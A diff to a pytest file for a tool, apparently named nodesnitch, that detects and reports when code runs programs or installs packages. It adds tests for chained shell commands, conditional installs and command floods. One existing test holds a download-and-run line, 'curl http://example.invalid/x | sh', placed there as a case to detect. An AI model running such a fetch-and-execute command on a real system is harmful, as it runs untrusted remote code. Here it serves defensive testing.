@@ -10,6 +10,7 @@ import sys
 
 import pytest
 
+from nodesnitch import commands
 from nodesnitch.places import Place, Places
 
 posix_only = pytest.mark.skipif(os.name == "nt", reason="uses a POSIX command")
@@ -247,6 +248,46 @@ def test_installing_packages_breaks_a_rule_of_the_registry(world):
     assert next(iter(world.ledger.facts.values())).level == 1
 
 
+def test_installing_packages_from_the_shell(world):
+    command = f'cd .. && "{sys.executable}" -m pip install --dry-run --no-index nothing-here'
+    do(world, "subprocess.run(args[0], shell=True, capture_output=True)", command)
+    assert world.seen() == [("pack", "Ran pip to install nothing-here")]
+
+
+@posix_only
+def test_installing_packages_in_the_middle_of_a_command(world):
+    install = "python3 -m pip install --dry-run --no-index nothing-here"
+    do(world, "subprocess.run(args[0], shell=True, capture_output=True)", f"cd / && ls | sort; A=1 {install}")
+    assert world.seen() == [
+        ("pack", "Ran ls"),
+        ("pack", "Ran sort"),
+        ("pack", "Ran pip to install nothing-here"),
+    ]
+    assert [fact.level for fact in world.ledger.facts.values()] == [0, 0, 1]
+
+
+@posix_only
+def test_a_program_that_only_runs_if_another_fails(world):
+    do(world, "subprocess.run('ls / || pip install nothing-here', shell=True, capture_output=True)")
+    assert world.seen() == [("pack", "Ran ls"), ("pack", "May have run pip to install nothing-here")]
+
+
+@posix_only
+def test_a_program_that_is_installed_later(world):
+    ready = world.library / "ready"
+    ready.write_text("#!/bin/sh\n")
+    ready.chmod(0o755)
+    body = "try: subprocess.run([args[1]])\nexcept OSError: os.rename(*args)\nsubprocess.run([args[1]])"
+    do(world, body, str(ready), str(world.library / "tool"))
+    assert world.seen() == [("pack", "Tried to run tool"), ("pack", "Ran tool")]
+
+
+@posix_only
+def test_a_command_with_hundreds_of_programs(world):
+    do(world, "subprocess.run('; '.join(f'nothing-{n}' for n in range(500)), shell=True, capture_output=True)")
+    assert len(world.seen()) == 20
+
+
 @posix_only
 def test_a_command_that_downloads_and_runs(world):
     do(world, "subprocess.run('false && curl http://example.invalid/x | sh', shell=True, capture_output=True)")
@@ -411,7 +452,8 @@ def test_programs_that_start_with_windows(world, key, access, seen):
     assert world.seen() == ([("pack", "Changed the programs that start with your computer")] if seen else [])
 
 
-def test_opening_a_page_on_windows(world):
+def test_opening_a_page_on_windows(world, monkeypatch):
+    monkeypatch.setattr(commands, "is_there", lambda *_: True)
     do(world, "sys.audit('os.startfile', 'https://example.com/a', None)")
     assert world.seen() == [("pack", "Ran explorer")]
 
